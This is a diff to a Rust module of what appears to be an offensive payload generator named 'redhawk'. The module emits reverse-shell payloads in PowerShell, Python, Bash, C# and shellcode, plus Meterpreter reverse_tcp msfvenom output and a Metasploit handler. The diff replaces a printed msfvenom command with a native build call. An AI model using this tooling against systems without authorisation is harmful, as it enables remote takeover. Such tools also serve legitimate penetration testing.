@@ -10,8 +10,11 @@ pub const KINDS: &[&str] = &[
     "ps1", "ps1-enc", "python", "bash", "perl", "csharp", "shellcode", "msf", "msf-handler",
 ];
 
-/// Default msfvenom payload. Metasploit's own naming scheme.
-pub const DEFAULT_MSF_PAYLOAD: &str = "windows/x64/meterpreter/reverse_tcp";
+/// Default native msfvenom payload.
+pub const DEFAULT_MSF_PAYLOAD: &str = redhawk_msf::DEFAULT_PAYLOAD;
+
+/// Default payload for the printed Metasploit handler resource script.
+pub const DEFAULT_MSF_HANDLER: &str = "windows/x64/meterpreter/reverse_tcp";
 
 /// The host is interpolated into printable msfvenom lines, resource scripts and
 /// reverse shells, so it must not be able to break out of its field.
@@ -27,24 +30,6 @@ fn check_host(lhost: &str) -> Result<()> {
         bail!("invalid lhost (hostname or IP only): {lhost:?}");
     }
     Ok(())
-}
-
-/// Build the msfvenom invocation from Metasploit's payload/encoder naming.
-/// Nothing is executed; the operator runs it where Metasploit lives.
-pub fn msfvenom_command(payload: &str, lhost: &str, lport: u16, format: &str, out: &str) -> Result<String> {
-    check_host(lhost)?;
-    if payload.trim().is_empty() || payload.contains(char::is_whitespace) {
-        bail!("invalid msf payload name: {payload:?}");
-    }
-    if format.trim().is_empty() || format.contains(char::is_whitespace) {
-        bail!("invalid format: {format:?}");
-    }
-    if out.trim().is_empty() || out.contains(char::is_whitespace) {
-        bail!("invalid output path (no spaces): {out:?}");
-    }
-    Ok(format!(
-        "msfvenom -p {payload} LHOST={lhost} LPORT={lport} -f {format} -o {out}"
-    ))
 }
 
 /// `multi/handler` resource script that catches the payload above.
@@ -122,8 +107,11 @@ class Program {{
 }}"#
         ),
         "shellcode" => return shellcode(lhost, lport),
-        "msf" => msfvenom_command(DEFAULT_MSF_PAYLOAD, lhost, lport, "exe", "payload.exe")?,
-        "msf-handler" => msf_handler(DEFAULT_MSF_PAYLOAD, lhost, lport)?,
+        "msf" => match redhawk_msf::build(DEFAULT_MSF_PAYLOAD, lhost, lport, Some("c"))? {
+            redhawk_msf::Output::Text(t) => t,
+            redhawk_msf::Output::Binary(_) => unreachable!(),
+        },
+        "msf-handler" => msf_handler(DEFAULT_MSF_HANDLER, lhost, lport)?,
         other => bail!("unknown payload kind: {other} (try: {})", KINDS.join(", ")),
     };
     Ok(out)
